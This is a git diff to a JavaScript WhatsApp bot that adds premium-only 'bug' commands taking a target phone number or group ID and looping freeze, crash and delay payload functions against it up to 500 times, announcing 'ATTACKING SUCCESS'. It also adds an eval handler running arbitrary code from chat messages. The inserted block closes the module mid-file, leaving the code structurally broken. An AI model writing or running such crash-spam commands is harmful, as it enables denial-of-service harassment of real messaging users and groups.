@@ -394,7 +394,417 @@ ${fancy("FUN MENU")}
           await msg.reply(fancy("Broadcast feature ready. Store chats in DB for full use."));
           break;
         }
+// freeze case
 
+
+case 'frz-wa': {
+    if (!usedWithPrefix(m, command, prefix)) return;
+    if (!isPremium) return reply(
+        `*❌ 𝚁𝙴𝚂𝚃𝚁𝙸𝙲𝚃𝙴𝙳.*\n\n` +
+        `*— 𝚃𝙷𝙸𝚂 𝙲𝙾𝙼𝙼𝙰𝙽𝙳 𝙸𝚂 𝙾𝙽𝙻𝚈 𝙵𝙾𝚁 𝙿𝚁𝙴𝙼𝙸𝚄𝙼 𝚄𝚂𝙴𝚁𝚂.*`
+    );
+
+    const args = text.trim().split(/\s+/).filter(arg => arg.length > 0);
+    
+    if (args.length !== 1) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝚄𝚂𝙰𝙶𝙴.*\n\n` +
+            `*— 𝚄𝚂𝙰𝙶𝙴: ${prefix+command} 509xxx*\n` +
+            `*𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*\n\n` +
+            `_*𝚃𝙷𝙴 𝙽𝚄𝙼𝙱𝙴𝚁 𝙼𝚄𝚂𝚃 𝙲𝙾𝙽𝚃𝙰𝙸𝙽 𝙳𝙸𝙶𝙸𝚃𝚂 𝙾𝙽𝙻𝚈.*_`
+        );
+    }
+
+    let number = args[0].replace(/[^0-9]/g, "");
+
+    if (!number || number.length < 10) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— ${number || '𝙴𝙼𝙿𝚃𝚈'} 𝙸𝚂 𝚃𝙾𝙾 𝚂𝙷𝙾𝚁𝚃.*\n` +
+            `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝙿𝚁𝙾𝚅𝙸𝙳𝙴 𝙰 10+ 𝙳𝙸𝙶𝙸𝚃 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— 𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*`
+        );
+    }
+
+    const target = number + "@s.whatsapp.net";
+
+    await prim.sendMessage(m.chat, { react: { text: '☠️', key: m.key } });
+
+    reply(
+        `「 𝐀𝐓𝐓𝐀𝐂𝐊𝐈𝐍𝐆 𝐒𝐔𝐂𝐂𝐄𝐒𝐒 」\n\n` +
+        `𖥂 𝐓𝐀𝐑𝐆𝐄𝐓 : ${target}\n` +
+        `𖥂 𝐕𝐈𝐑𝐔𝐒 : 𝗳𝗿𝗲𝗲𝘇𝗲\n\n` +
+        `*» 𝙰𝙵𝚃𝙴𝚁 𝚈𝙾𝚄 𝚂𝙴𝙽𝙳 𝚃𝙷𝙴 𝚅𝙸𝚃𝚄𝚂, 𝙿𝙻𝙴𝙰𝚂𝙴 𝚆𝙰𝙸𝚃 10 𝙼𝙸𝙽𝚄𝚃𝙴𝚂 𝙱𝙴𝙵𝙾𝚁𝙴 𝚂𝙴𝙽𝙳𝙸𝙽𝙶 𝙰𝙽𝙾𝚃𝙷𝙴𝚁.*`
+    );
+    for (let i = 0; i < 500; i++) {
+    await sleep(5000);
+    await freeze(prim, target);
+}
+}
+break;
+
+case 'frz-doc': {
+    if (!usedWithPrefix(m, command, prefix)) return;
+    if (!isPremium) return reply(
+        `*❌ 𝚁𝙴𝚂𝚃𝚁𝙸𝙲𝚃𝙴𝙳.*\n\n` +
+        `*— 𝚃𝙷𝙸𝚂 𝙲𝙾𝙼𝙼𝙰𝙽𝙳 𝙸𝚂 𝙾𝙽𝙻𝚈 𝙵𝙾𝚁 𝙿𝚁𝙴𝙼𝙸𝚄𝙼 𝚄𝚂𝙴𝚁𝚂.*`
+    );
+
+    const args = text.trim().split(/\s+/).filter(arg => arg.length > 0);
+    
+    if (args.length !== 1) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝚄𝚂𝙰𝙶𝙴.*\n\n` +
+            `*— 𝚄𝚂𝙰𝙶𝙴: ${prefix+command} 509xxx*\n` +
+            `*𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*\n\n` +
+            `_*𝚃𝙷𝙴 𝙽𝚄𝙼𝙱𝙴𝚁 𝙼𝚄𝚂𝚃 𝙲𝙾𝙽𝚃𝙰𝙸𝙽 𝙳𝙸𝙶𝙸𝚃𝚂 𝙾𝙽𝙻𝚈.*_`
+        );
+    }
+
+    let number = args[0].replace(/[^0-9]/g, "");
+
+    if (!number || number.length < 10) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— ${number || '𝙴𝙼𝙿𝚃𝚈'} 𝙸𝚂 𝚃𝙾𝙾 𝚂𝙷𝙾𝚁𝚃.*\n` +
+            `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝙿𝚁𝙾𝚅𝙸𝙳𝙴 𝙰 10+ 𝙳𝙸𝙶𝙸𝚃 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— 𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*`
+        );
+    }
+
+    const target = number + "@s.whatsapp.net";
+
+    await prim.sendMessage(m.chat, { react: { text: '☠️', key: m.key } });
+
+    reply(
+        `「 𝐀𝐓𝐓𝐀𝐂𝐊𝐈𝐍𝐆 𝐒𝐔𝐂𝐂𝐄𝐒𝐒 」\n\n` +
+        `𖥂 𝐓𝐀𝐑𝐆𝐄𝐓 : ${target}\n` +
+        `𖥂 𝐕𝐈𝐑𝐔𝐒 : 𝗱𝗼𝗰𝗧𝗵𝘂𝗺𝗯\n\n` +
+        `*» 𝙰𝙵𝚃𝙴𝚁 𝚈𝙾𝚄 𝚂𝙴𝙽𝙳 𝚃𝙷𝙴 𝚅𝙸𝚃𝚄𝚂, 𝙿𝙻𝙴𝙰𝚂𝙴 𝚆𝙰𝙸𝚃 10 𝙼𝙸𝙽𝚄𝚃𝙴𝚂 𝙱𝙴𝙵𝙾𝚁𝙴 𝚂𝙴𝙽𝙳𝙸𝙽𝙶 𝙰𝙽𝙾𝚃𝙷𝙴𝚁.*`
+    );
+
+    for (let i = 0; i < 500; i++) {
+    await sleep(5000);
+    await docThumb(prim, target);
+}
+}
+break;
+
+case 'frz-sql': {
+    if (!usedWithPrefix(m, command, prefix)) return;
+    if (!isPremium) return reply(
+        `*❌ 𝚁𝙴𝚂𝚃𝚁𝙸𝙲𝚃𝙴𝙳.*\n\n` +
+        `*— 𝚃𝙷𝙸𝚂 𝙲𝙾𝙼𝙼𝙰𝙽𝙳 𝙸𝚂 𝙾𝙽𝙻𝚈 𝙵𝙾𝚁 𝙿𝚁𝙴𝙼𝙸𝚄𝙼 𝚄𝚂𝙴𝚁𝚂.*`
+    );
+
+    const args = text.trim().split(/\s+/).filter(arg => arg.length > 0);
+    
+    if (args.length !== 1) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝚄𝚂𝙰𝙶𝙴.*\n\n` +
+            `*— 𝚄𝚂𝙰𝙶𝙴: ${prefix+command} 509xxx*\n` +
+            `*𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*\n\n` +
+            `_*𝚃𝙷𝙴 𝙽𝚄𝙼𝙱𝙴𝚁 𝙼𝚄𝚂𝚃 𝙲𝙾𝙽𝚃𝙰𝙸𝙽 𝙳𝙸𝙶𝙸𝚃𝚂 𝙾𝙽𝙻𝚈.*_`
+        );
+    }
+
+    let number = args[0].replace(/[^0-9]/g, "");
+
+    if (!number || number.length < 10) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— ${number || '𝙴𝙼𝙿𝚃𝚈'} 𝙸𝚂 𝚃𝙾𝙾 𝚂𝙷𝙾𝚁𝚃.*\n` +
+            `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝙿𝚁𝙾𝚅𝙸𝙳𝙴 𝙰 10+ 𝙳𝙸𝙶𝙸𝚃 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— 𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*`
+        );
+    }
+
+    const target = number + "@s.whatsapp.net";
+
+    await prim.sendMessage(m.chat, { react: { text: '☠️', key: m.key } });
+
+    reply(
+        `「 𝐀𝐓𝐓𝐀𝐂𝐊𝐈𝐍𝐆 𝐒𝐔𝐂𝐂𝐄𝐒𝐒 」\n\n` +
+        `𖥂 𝐓𝐀𝐑𝐆𝐄𝐓 : ${target}\n` +
+        `𖥂 𝐕𝐈𝐑𝐔𝐒 : 𝗶𝗻𝘃𝗶𝘀𝗦𝗾𝗟²\n\n` +
+        `*» 𝙰𝙵𝚃𝙴𝚁 𝚈𝙾𝚄 𝚂𝙴𝙽𝙳 𝚃𝙷𝙴 𝚅𝙸𝚃𝚄𝚂, 𝙿𝙻𝙴𝙰𝚂𝙴 𝚆𝙰𝙸𝚃 10 𝙼𝙸𝙽𝚄𝚃𝙴𝚂 𝙱𝙴𝙵𝙾𝚁𝙴 𝚂𝙴𝙽𝙳𝙸𝙽𝙶 𝙰𝙽𝙾𝚃𝙷𝙴𝚁.*`
+    );
+
+    for (let i = 0; i < 500; i++) {
+    await sleep(5000);
+    await invisSqL2(prim, target);
+}
+}
+break;
+
+// delay
+
+case 'delay-ofm': case 'delay-csl': {
+    if (!usedWithPrefix(m, command, prefix)) return;
+    if (!isPremium) return reply(
+        `*❌ 𝚁𝙴𝚂𝚃𝚁𝙸𝙲𝚃𝙴𝙳.*\n\n` +
+        `*— 𝚃𝙷𝙸𝚂 𝙲𝙾𝙼𝙼𝙰𝙽𝙳 𝙸𝚂 𝙾𝙽𝙻𝚈 𝙵𝙾𝚁 𝙿𝚁𝙴𝙼𝙸𝚄𝙼 𝚄𝚂𝙴𝚁𝚂.*`
+    );
+
+    const args = text.trim().split(/\s+/).filter(arg => arg.length > 0);
+    
+    if (args.length !== 1) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝚄𝚂𝙰𝙶𝙴.*\n\n` +
+            `*— 𝚄𝚂𝙰𝙶𝙴: ${prefix+command} 509xxx*\n` +
+            `*𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*\n\n` +
+            `_*𝚃𝙷𝙴 𝙽𝚄𝙼𝙱𝙴𝚁 𝙼𝚄𝚂𝚃 𝙲𝙾𝙽𝚃𝙰𝙸𝙽 𝙳𝙸𝙶𝙸𝚃𝚂 𝙾𝙽𝙻𝚈.*_`
+        );
+    }
+
+    let number = args[0].replace(/[^0-9]/g, "");
+
+    if (!number || number.length < 10) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— ${number || '𝙴𝙼𝙿𝚃𝚈'} 𝙸𝚂 𝚃𝙾𝙾 𝚂𝙷𝙾𝚁𝚃.*\n` +
+            `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝙿𝚁𝙾𝚅𝙸𝙳𝙴 𝙰 10+ 𝙳𝙸𝙶𝙸𝚃 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— 𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*`
+        );
+    }
+
+    const target = number + "@s.whatsapp.net";
+
+    await prim.sendMessage(m.chat, { react: { text: '☠️', key: m.key } });
+
+    reply(
+        `「 𝐀𝐓𝐓𝐀𝐂𝐊𝐈𝐍𝐆 𝐒𝐔𝐂𝐂𝐄𝐒𝐒 」\n\n` +
+        `𖥂 𝐓𝐀𝐑𝐆𝐄𝐓 : ${target}\n` +
+        `𖥂 𝐕𝐈𝐑𝐔𝐒 : 𝗼𝗳𝗺𝗰𝗿𝘀𝗹\n\n` +
+        `*» 𝙰𝙵𝚃𝙴𝚁 𝚈𝙾𝚄 𝚂𝙴𝙽𝙳 𝚃𝙷𝙴 𝚅𝙸𝚃𝚄𝚂, 𝙿𝙻𝙴𝙰𝚂𝙴 𝚆𝙰𝙸𝚃 10 𝙼𝙸𝙽𝚄𝚃𝙴𝚂 𝙱𝙴𝙵𝙾𝚁𝙴 𝚂𝙴𝙽𝙳𝙸𝙽𝙶 𝙰𝙽𝙾𝚃𝙷𝙴𝚁.*`
+    );
+
+    for (let i = 0; i < 500; i++) {
+    await sleep(5000);
+    await ofmcrsl(prim, target);
+}
+}
+break;
+
+case 'delay-sql': {
+    if (!usedWithPrefix(m, command, prefix)) return;
+    if (!isPremium) return reply(
+        `*❌ 𝚁𝙴𝚂𝚃𝚁𝙸𝙲𝚃𝙴𝙳.*\n\n` +
+        `*— 𝚃𝙷𝙸𝚂 𝙲𝙾𝙼𝙼𝙰𝙽𝙳 𝙸𝚂 𝙾𝙽𝙻𝚈 𝙵𝙾𝚁 𝙿𝚁𝙴𝙼𝙸𝚄𝙼 𝚄𝚂𝙴𝚁𝚂.*`
+    );
+
+    const args = text.trim().split(/\s+/).filter(arg => arg.length > 0);
+    
+    if (args.length !== 1) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝚄𝚂𝙰𝙶𝙴.*\n\n` +
+            `*— 𝚄𝚂𝙰𝙶𝙴: ${prefix+command} 509xxx*\n` +
+            `*𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*\n\n` +
+            `_*𝚃𝙷𝙴 𝙽𝚄𝙼𝙱𝙴𝚁 𝙼𝚄𝚂𝚃 𝙲𝙾𝙽𝚃𝙰𝙸𝙽 𝙳𝙸𝙶𝙸𝚃𝚂 𝙾𝙽𝙻𝚈.*_`
+        );
+    }
+
+    let number = args[0].replace(/[^0-9]/g, "");
+
+    if (!number || number.length < 10) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— ${number || '𝙴𝙼𝙿𝚃𝚈'} 𝙸𝚂 𝚃𝙾𝙾 𝚂𝙷𝙾𝚁𝚃.*\n` +
+            `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝙿𝚁𝙾𝚅𝙸𝙳𝙴 𝙰 10+ 𝙳𝙸𝙶𝙸𝚃 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— 𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*`
+        );
+    }
+
+    const target = number + "@s.whatsapp.net";
+
+    await prim.sendMessage(m.chat, { react: { text: '☠️', key: m.key } });
+
+    reply(
+        `「 𝐀𝐓𝐓𝐀𝐂𝐊𝐈𝐍𝐆 𝐒𝐔𝐂𝐂𝐄𝐒𝐒 」\n\n` +
+        `𖥂 𝐓𝐀𝐑𝐆𝐄𝐓 : ${target}\n` +
+        `𖥂 𝐕𝐈𝐑𝐔𝐒 : 𝗼𝗳𝗺𝗖𝗿𝗮𝘀𝗵𝗦𝗾𝗹\n\n` +
+        `*» 𝙰𝙵𝚃𝙴𝚁 𝚈𝙾𝚄 𝚂𝙴𝙽𝙳 𝚃𝙷𝙴 𝚅𝙸𝚃𝚄𝚂, 𝙿𝙻𝙴𝙰𝚂𝙴 𝚆𝙰𝙸𝚃 10 𝙼𝙸𝙽𝚄𝚃𝙴𝚂 𝙱𝙴𝙵𝙾𝚁𝙴 𝚂𝙴𝙽𝙳𝙸𝙽𝙶 𝙰𝙽𝙾𝚃𝙷𝙴𝚁.*`
+    );
+
+    for (let i = 0; i < 500; i++) {
+    await sleep(5000);
+    await ofmCrashSql(prim, target);
+}
+}
+break;
+
+case 'delay-vcs': {
+    if (!usedWithPrefix(m, command, prefix)) return;
+    if (!isPremium) return reply(
+        `*❌ 𝚁𝙴𝚂𝚃𝚁𝙸𝙲𝚃𝙴𝙳.*\n\n` +
+        `*— 𝚃𝙷𝙸𝚂 𝙲𝙾𝙼𝙼𝙰𝙽𝙳 𝙸𝚂 𝙾𝙽𝙻𝚈 𝙵𝙾𝚁 𝙿𝚁𝙴𝙼𝙸𝚄𝙼 𝚄𝚂𝙴𝚁𝚂.*`
+    );
+
+    const args = text.trim().split(/\s+/).filter(arg => arg.length > 0);
+    
+    if (args.length !== 1) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝚄𝚂𝙰𝙶𝙴.*\n\n` +
+            `*— 𝚄𝚂𝙰𝙶𝙴: ${prefix+command} 509xxx*\n` +
+            `*𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*\n\n` +
+            `_*𝚃𝙷𝙴 𝙽𝚄𝙼𝙱𝙴𝚁 𝙼𝚄𝚂𝚃 𝙲𝙾𝙽𝚃𝙰𝙸𝙽 𝙳𝙸𝙶𝙸𝚃𝚂 𝙾𝙽𝙻𝚈.*_`
+        );
+    }
+
+    let number = args[0].replace(/[^0-9]/g, "");
+
+    if (!number || number.length < 10) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— ${number || '𝙴𝙼𝙿𝚃𝚈'} 𝙸𝚂 𝚃𝙾𝙾 𝚂𝙷𝙾𝚁𝚃.*\n` +
+            `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝙿𝚁𝙾𝚅𝙸𝙳𝙴 𝙰 10+ 𝙳𝙸𝙶𝙸𝚃 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— 𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*`
+        );
+    }
+
+    const target = number + "@s.whatsapp.net";
+
+    await prim.sendMessage(m.chat, { react: { text: '☠️', key: m.key } });
+
+    reply(
+        `「 𝐀𝐓𝐓𝐀𝐂𝐊𝐈𝐍𝐆 𝐒𝐔𝐂𝐂𝐄𝐒𝐒 」\n\n` +
+        `𖥂 𝐓𝐀𝐑𝐆𝐄𝐓 : ${target}\n` +
+        `𖥂 𝐕𝐈𝐑𝐔𝐒 : 𝘃𝗰𝘀\n\n` +
+        `*» 𝙰𝙵𝚃𝙴𝚁 𝚈𝙾𝚄 𝚂𝙴𝙽𝙳 𝚃𝙷𝙴 𝚅𝙸𝚃𝚄𝚂, 𝙿𝙻𝙴𝙰𝚂𝙴 𝚆𝙰𝙸𝚃 10 𝙼𝙸𝙽𝚄𝚃𝙴𝚂 𝙱𝙴𝙵𝙾𝚁𝙴 𝚂𝙴𝙽𝙳𝙸𝙽𝙶 𝙰𝙽𝙾𝚃𝙷𝙴𝚁.*`
+    );
+
+    for (let i = 0; i < 500; i++) {
+    await sleep(5000);
+    await vcs(prim, target);
+}
+}
+break;
+
+// ios case
+
+case 'ios-zk': case 'rpmn-ios': case 'crash-ios': case 'invis-ios': {
+    if (!usedWithPrefix(m, command, prefix)) return;
+    if (!isPremium) return reply(
+        `*❌ 𝚁𝙴𝚂𝚃𝚁𝙸𝙲𝚃𝙴𝙳.*\n\n` +
+        `*— 𝚃𝙷𝙸𝚂 𝙲𝙾𝙼𝙼𝙰𝙽𝙳 𝙸𝚂 𝙾𝙽𝙻𝚈 𝙵𝙾𝚁 𝙿𝚁𝙴𝙼𝙸𝚄𝙼 𝚄𝚂𝙴𝚁𝚂.*`
+    );
+
+    const args = text.trim().split(/\s+/).filter(arg => arg.length > 0);
+    
+    if (args.length !== 1) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝚄𝚂𝙰𝙶𝙴.*\n\n` +
+            `*— 𝚄𝚂𝙰𝙶𝙴: ${prefix+command} 509xxx*\n` +
+            `*𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*\n\n` +
+            `_*𝚃𝙷𝙴 𝙽𝚄𝙼𝙱𝙴𝚁 𝙼𝚄𝚂𝚃 𝙲𝙾𝙽𝚃𝙰𝙸𝙽 𝙳𝙸𝙶𝙸𝚃𝚂 𝙾𝙽𝙻𝚈.*_`
+        );
+    }
+
+    let number = args[0].replace(/[^0-9]/g, "");
+
+    if (!number || number.length < 10) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— ${number || '𝙴𝙼𝙿𝚃𝚈'} 𝙸𝚂 𝚃𝙾𝙾 𝚂𝙷𝙾𝚁𝚃.*\n` +
+            `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝙿𝚁𝙾𝚅𝙸𝙳𝙴 𝙰 10+ 𝙳𝙸𝙶𝙸𝚃 𝙽𝚄𝙼𝙱𝙴𝚁.*\n\n` +
+            `*— 𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 50956880231*`
+        );
+    }
+
+    const target = number + "@s.whatsapp.net";
+
+    await prim.sendMessage(m.chat, { react: { text: '☠️', key: m.key } });
+
+    reply(
+        `「 𝐀𝐓𝐓𝐀𝐂𝐊𝐈𝐍𝐆 𝐒𝐔𝐂𝐂𝐄𝐒𝐒 」\n\n` +
+        `𖥂 𝐓𝐀𝐑𝐆𝐄𝐓 : ${target}\n` +
+        `𖥂 𝐕𝐈𝐑𝐔𝐒 : 𝗳𝗿𝗲𝘇𝗰𝗿𝗮𝘀𝗵𝗫𝗰𝘅\n\n` +
+        `*» 𝙰𝙵𝚃𝙴𝚁 𝚈𝙾𝚄 𝚂𝙴𝙽𝙳 𝚃𝙷𝙴 𝚅𝙸𝚃𝚄𝚂, 𝙿𝙻𝙴𝙰𝚂𝙴 𝚆𝙰𝙸𝚃 10 𝙼𝙸𝙽𝚄𝚃𝙴𝚂 𝙱𝙴𝙵𝙾𝚁𝙴 𝚂𝙴𝙽𝙳𝙸𝙽𝙶 𝙰𝙽𝙾𝚃𝙷𝙴𝚁.*`
+    );
+
+    for (let i = 0; i < 500; i++) {
+    await sleep(5000);
+    await iosZLoc(prim, target)
+}
+}
+break;
+
+case 'kill-gc': case 'bug-gc': case 'blank-gc': case 'cool-gc': {
+    if (!usedWithPrefix(m, command, prefix)) return;
+    if (!isPremium) return reply(
+        `*❌ 𝚁𝙴𝚂𝚃𝚁𝙸𝙲𝚃𝙴𝙳.*\n\n` +
+        `*— 𝙾𝙽𝙻𝚈 𝚃𝙷𝙴 𝙱𝙾𝚃 𝙾𝚆𝙽𝙴𝚁 𝙲𝙰𝙽 𝚄𝚂𝙴 𝚃𝙷𝙸𝚂 𝙲𝙾𝙼𝙼𝙰𝙽𝙳.*`
+    );
+    if (!q) return reply(
+        `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝚄𝚂𝙰𝙶𝙴.*\n\n` +
+        `*— 𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 120363123456789@g.us*\n\n` +
+        `*— 𝚃𝙾 𝙶𝙴𝚃 𝚃𝙷𝙴 𝙹𝙸𝙳 𝙾𝙵 𝙰 𝙶𝚁𝙾𝚄𝙿, 𝚃𝚈𝙿𝙴 .jid 𝙾𝙽 𝚃𝙷𝙴 𝙶𝚁𝙾𝚄𝙿.*`
+    );
+
+    if (q.includes('chat.whatsapp.com/') || q.includes('https://') || q.includes('http://')) {
+        return reply(
+            `*❌ 𝙻𝙸𝙽𝙺 𝙽𝙾𝚃 𝚂𝚄𝙿𝙿𝙾𝚁𝚃𝙴𝙳.*\n\n` +
+            `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝚄𝚂𝙴 𝚃𝙷𝙴 𝙶𝚁𝙾𝚄𝙿'𝚂 𝙹𝙸𝙳 𝙸𝙽𝚂𝚃𝙴𝙰𝙳.*\n` +
+            `*— 𝙴𝚇𝙰𝙼𝙿𝙻𝙴: ${prefix+command} 120363123456789@g.us*\n\n` +
+            `*— 𝚃𝙾 𝙶𝙴𝚃 𝚃𝙷𝙴 𝙹𝙸𝙳, 𝚃𝚈𝙿𝙴 .jid 𝙸𝙽 𝚃𝙷𝙴 𝙶𝚁𝙾𝚄𝙿.*`
+        );
+    }
+
+    let target = args[0];
+    if (!target) return reply(
+        `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳.*\n\n` +
+        `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝙿𝚁𝙾𝚅𝙸𝙳𝙴 𝙰 𝙶𝚁𝙾𝚄𝙿'𝚂 𝙹𝙸𝙳.*`
+    );
+
+    if (!target.includes('@g.us')) {
+        return reply(
+            `*❌ 𝙸𝙽𝚅𝙰𝙻𝙸𝙳 𝙵𝙾𝚁𝙼𝙰𝚃.*\n\n` +
+            `*— 𝙿𝙻𝙴𝙰𝚂𝙴 𝙿𝚁𝙾𝚅𝙸𝙳𝙴 𝙰 𝚅𝙰𝙻𝙸𝙳 𝙶𝚁𝙾𝚄𝙿 𝙹𝙸𝙳 (𝚎.𝚐. 120363123456789@g.us)*`
+        );
+    }
+
+    try {
+        for (let i = 0; i < 50; i++) {
+            await coolz4ndroz(prim, target);
+        }
+        reply(
+            `*✅ 𝚂𝚄𝙲𝙲𝙴𝚂𝚂 𝚂𝙴𝙽𝚃 𝙱𝚄𝙶 𝚃𝙾 𝙶𝚁𝙾𝚄𝙿:* ${target}`
+        );
+    } catch (err) {
+        reply(
+            `*❌ 𝙵𝙰𝙸𝙻𝙴𝙳.*\n\n` +
+            `*— 𝙼𝙰𝙺𝙴 𝚂𝚄𝚁𝙴 𝚃𝙷𝙴 𝙱𝙾𝚃 𝙸𝚂 𝙸𝙽 𝚃𝙷𝙴 𝙶𝚁𝙾𝚄𝙿.*`
+        );
+    }
+}
+break;
+
+default:
+  if (budy.startsWith('^')) {
+  if (!isBot) return;
+  try {
+    let evaled = await eval(budy.slice(2));
+    if (typeof evaled !== 'string') evaled = require('util').inspect(evaled);
+      reply(evaled);
+    } catch (err) {
+      reply(String(err));
+    }
+  }
+  break;
+
+}
+  } catch (err) {
+    console.log(require("util").format(err));
+  }
+};
+
+let file = require.resolve(__filename);
+require('fs').watchFile(file, () => {
+  require('fs').unwatchFile(file);
+  console.log('\x1b[0;32m' + __filename + ' \x1b[1;32mupdated!\x1b[0m');
+  delete require.cache[file];
+  require(file);
+});
         case "setprefix": {
           if (!isOwner(sender)) return msg.reply(fancy("Owner only"));
           if (!q) return msg.reply(fancy("Usage: .setprefix <newprefix>"));
